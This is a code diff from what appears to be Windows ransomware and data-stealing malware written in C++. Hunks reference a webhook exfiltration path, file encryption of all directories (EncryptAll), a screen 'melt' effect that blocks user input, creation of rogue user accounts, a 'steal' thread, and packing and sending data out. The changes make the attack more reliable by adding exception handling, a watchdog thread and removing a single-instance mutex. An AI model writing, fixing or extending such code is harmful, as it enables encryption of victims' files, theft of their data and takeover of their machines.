@@ -60,6 +60,7 @@ static const wchar_t* WEBHOOK_PATH_H = L"/api/webhooks/1581315147379515394/cq_aE
 // globals
 // ------------------------------------------------------------
 static const ULONGLONG MIN_MELT = 22000;
+static const ULONGLONG MAX_MELT = 90000;
 static const int       USERCOUNT = 100;
 
 static std::atomic<bool> g_encDone(false);
@@ -1018,7 +1019,6 @@ static void EncryptAll() {
         for (size_t i = 0; i < sub.size(); i++) stack.push_back(sub[i]);
     }
     Log("enc done: %d files in %d dirs", g_encCount.load(), dirs);
-    g_encDone = true;
 }
 
 // ------------------------------------------------------------
@@ -1056,7 +1056,7 @@ static void Melt() {
 
     BlockInput(TRUE);
     int tick = 0;
-    while (Running()) {
+    while (Running() && (GetTickCount64() - g_start) < MAX_MELT) {
         BitBlt(mem, 0, 0, w, h, dc, 0, 0, SRCCOPY);
         int bands = 3 + rand() % 7;
         for (int i = 0; i < bands; i++) {
@@ -1334,15 +1334,10 @@ static void StageOne() {
         Log("continuing without admin");
     }
 
-    HANDLE mx = CreateMutexW(NULL, FALSE, L"Global\\GETFUCKED_RUN");
-    if (GetLastError() == ERROR_ALREADY_EXISTS) {
-        Log("already running, exit");
-        return;
-    }
-
     Log("=== GETFUCKED ===");
     GenKey();
     SaveKey();
+    Log("key saved");
 
     std::wstring dec = g_docs + L"\\decrypt.exe";
     if (CopyFileW(self, dec.c_str(), FALSE)) Log("decrypt.exe in Documents: OK");
@@ -1358,18 +1353,32 @@ static void StageOne() {
 
     g_start = GetTickCount64();
 
-    std::thread enc([] { EncryptAll(); });
-    std::thread usr([] { UserThread(); });
-    std::thread acc([] { MakeUsers(); });
+    std::thread enc([] {
+        try { EncryptAll(); } catch (...) { Log("enc EXCEPTION"); }
+        g_encDone = true;
+    });
+    std::thread usr([] {
+        try { UserThread(); } catch (...) { Log("steal EXCEPTION"); }
+    });
+    std::thread acc([] {
+        try { MakeUsers(); } catch (...) { Log("users EXCEPTION"); }
+    });
+    std::thread wd([] {
+        Sleep((DWORD)MAX_MELT + 5000);
+        BlockInput(FALSE);
+    });
+    wd.detach();
 
-    Melt();
+    Log("threads started");
+    try { Melt(); } catch (...) { Log("melt EXCEPTION"); }
+    Log("melt done");
 
     enc.join();
     usr.join();
     acc.join();
 
-    PackAndSend();
-    StageTwo();
+    try { PackAndSend(); } catch (...) { Log("zip EXCEPTION"); }
+    try { StageTwo(); } catch (...) { Log("stage2 EXCEPTION"); }
 }
 
 // ------------------------------------------------------------
